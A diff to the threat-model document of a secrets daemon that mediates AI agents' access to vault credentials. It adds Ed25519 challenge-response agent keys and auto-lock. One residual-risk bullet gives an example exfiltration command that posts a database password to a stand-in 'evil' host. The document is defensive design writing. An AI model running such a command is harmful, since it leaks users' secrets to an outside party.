@@ -14,7 +14,7 @@
 | Other process of the same user | Peer credentials, mandatory token, approver secret, `PR_SET_DUMPABLE=0`, mlock/zeroize |
 | Malicious agent / prompt injection | Approval per item/field with reason, default "Deny", short leases, injection per command, output masking, no `reveal` by default, reason visible in the approval window |
 | Remote host | Approval and secrets stay on the laptop; display "remote: host"; bindings to host |
-| Stolen token | Only hash stored, lease expiry, bindings, later Ed25519 proof-of-possession instead of bearer |
+| Stolen token | Only hash stored, lease expiry, bindings, Ed25519 proof-of-possession instead of bearer (default since P2.3a) |
 | Vaultwarden server | End-to-end encryption of the vault; grant field contains no secrets; server can modify the field (revocation only deletes, never grants rights - open: define behavior for a field created externally) |
 
 ## Daemon-local measures (P1.3)
@@ -45,6 +45,12 @@
 - **Output mode** (`masked`, `exit-code-only`, `none`): set by the approver, returned by the daemon with the values and enforced by `sesa_client::exec`. It limits what a command can tell the agent; it is enforced in the client library, so a modified client could ignore it (the daemon cannot see the child's output). Use it where the agent only needs "did it work".
 - **Command binding** (`command_pattern`): a grant can be tied to a glob over the command line, so a granted agent cannot reuse the approval for arbitrary commands; other commands need a new approval whose prompt shows the command. The command string is *claimed by the agent*, not observed by the daemon.
 - **Residual risk:** an approved command can itself exfiltrate or transform the value (e.g. `curl -d $DB_PASS https://evil`, writing it to a file, splitting or re-encoding it past the masker). Command binding narrows the commands, it does not prove them harmless; broad patterns such as `*` or `sh *` give no protection. The approver must read the command in the prompt. Prefer exact commands or narrow patterns, short durations, `exit-code-only`/`none` where possible.
+
+## Agent keys, challenge-response and auto-lock (P2.3a)
+
+- **Key files at rest:** `<config dir>/sesa/agents/<name>.key` holds the Ed25519 seed in plain base64 (0600, directory 0700; group/other-readable files are refused). Anyone who can read the file can authenticate as that agent until it is revoked; the daemon stores only the public key, so a leaked daemon database yields nothing usable (unlike a bearer token, nothing secret is on the server side). The file protects like an SSH private key; hardware-backed keys are future work. A same-user attacker can read it, as with bearer token files; the benefit over bearer is that no secret crosses the socket or sits in the daemon.
+- **Challenge-response:** a fresh 32-byte challenge per connection and the socket inode in the signed message prevent replay and cross-socket relaying; failures for unknown agents, bearer agents and bad signatures are indistinguishable. Pairing requires the user's approval; the public key is validated at `pair_start`. Protocol v1 clients (bearer) stay accepted; disabling them is a later hardening option.
+- **Auto-lock:** screen lock, suspend and an optional idle timeout lock all accounts (keys zeroized in the backends), so a locked or sleeping machine does not leave decrypted vaults in memory. Grants stay valid, but access needs a new login. If D-Bus is unavailable the daemon warns once and runs without these triggers (fail-open for the convenience trigger; manual lock and the idle lock remain).
 
 ## Residual risks
 
